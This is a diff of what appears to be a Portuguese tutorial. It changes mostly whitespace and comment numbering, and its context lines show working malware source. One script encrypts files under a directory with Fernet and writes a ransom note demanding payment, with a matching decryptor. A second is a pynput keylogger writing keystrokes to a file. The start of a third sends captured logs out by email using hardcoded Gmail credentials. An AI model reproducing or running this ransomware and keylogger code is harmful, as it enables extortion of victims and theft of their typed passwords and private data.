@@ -30,16 +30,19 @@ from cryptography.fernet import Fernet
 import os
 
 #1. Gerar uma chave de criptografia e salvar.
+
 def gerar_chave():
     chave = Fernet.generate_key() 
     with open("chave.key", "wb") as chave_file:
         chave_file.write(chave)
 
 #2. Carregar a chave salva
+
 def carregar_chave():
     return open("chave.key", "rb").read()
 
 #3. Criptografar um unico arquivo
+
 def criptografar_arquivo(arquivo, chave):
     f = Fernet(chave)
     with open(arquivo, "rb") as file:
@@ -49,6 +52,7 @@ def criptografar_arquivo(arquivo, chave):
             file.write(dados_encriptados)
 
 #4. Encontrar arquivos para criptografar
+
 def encontrar_arquivos(diretorio):
     lista = []
     for raiz, _, arquivos in os.walk(diretorio):
@@ -59,6 +63,7 @@ def encontrar_arquivos(diretorio):
     return lista
 
 #5. Mensagem de resgate
+
 def criar_mensagem_resgate():
     with open("leia isso.txt", "w") as f:
         f.write("Seus arquivos foram criptografados!\n")
@@ -66,6 +71,7 @@ def criar_mensagem_resgate():
         f.write("Depois do pagamento, enviaremos a chave para vc descriptografar seus dados\n")
 
 #6. Execução principal
+
 def main():
     gerar_chave()
     chave = carregar_chave()
@@ -97,6 +103,7 @@ from cryptography.fernet import Fernet
 import os
 
 #1. descriptografar
+
 def carregar_chave():
     return open("chave.key", "rb").read()
 
@@ -109,6 +116,7 @@ def descriptografar_arquivo(arquivo, chave):
         file.write(dados_descriptografados)
 
 #2. Encontrar arquivos para criptografar
+
 def encontrar_arquivos(diretorio):
     lista = []
     for raiz, _, arquivos in os.walk(diretorio):
@@ -119,6 +127,7 @@ def encontrar_arquivos(diretorio):
     return lista 
 
 #3. Execução principal
+
 def main():
     chave = carregar_chave()
     arquivos = encontrar_arquivos("test_files")
@@ -139,7 +148,6 @@ Obs:E verifique que seus arquivos foram restaurados.
 
 CRIANDO UM KEYLOGGER DE CAPTURA DO TECLADO
 
-
 2 - Usando VsCode para criar o ambiente de desevolvimento.
 2.1 - Crie um pasta e a nomeie como keylogger.
 2.2 - Clique com botao direito nela e abra com o vscode.
@@ -148,6 +156,7 @@ CRIANDO UM KEYLOGGER DE CAPTURA DO TECLADO
 from pynput import keyboard
 
 #1. Teclas a serem ignoradas na captura.
+
 IGNORAR = {
     keyboard.Key.shift,
     keyboard.Key.shift_r,
@@ -160,12 +169,17 @@ IGNORAR = {
 }
 
 #2. Função de captura das teclas digitadas.
+
 def on_press(key):
     try:
-    # se for uma tecla normal(letra, numero, simbolo).
+    
+    #2.1. se for uma tecla normal(letra, numero, simbolo).
+    
         with open('log.txt', 'a', encoding='utf-8') as f:
             f.write(key.char)
-    # se for uma exceção as teclas acima.
+            
+    #2.2. se for uma exceção as teclas acima.
+    
     except AttributeError:
         with open('log.txt', 'a', encoding='utf-8') as f:
             if key == keyboard.Key.space:
@@ -184,6 +198,7 @@ def on_press(key):
                 f.write(f'[{key}]') 
                                               
 #3. Codigo principal
+
         with keyboard.Listener(on_press=on_press) as listener:
                listener.join()
 
@@ -208,6 +223,7 @@ from threading import Timer
 log=''
 
 #2. crie um email de teste e configure na sua conta toda a autenticação em dois fatores.
+
 EMAIL_ORIGEM = 'testmail@gmail.com'
 EMAIL_DESTINO = 'testmail@gmail.com'
 SENHA_EMAIL = '1q2w3e!Q@W#E'
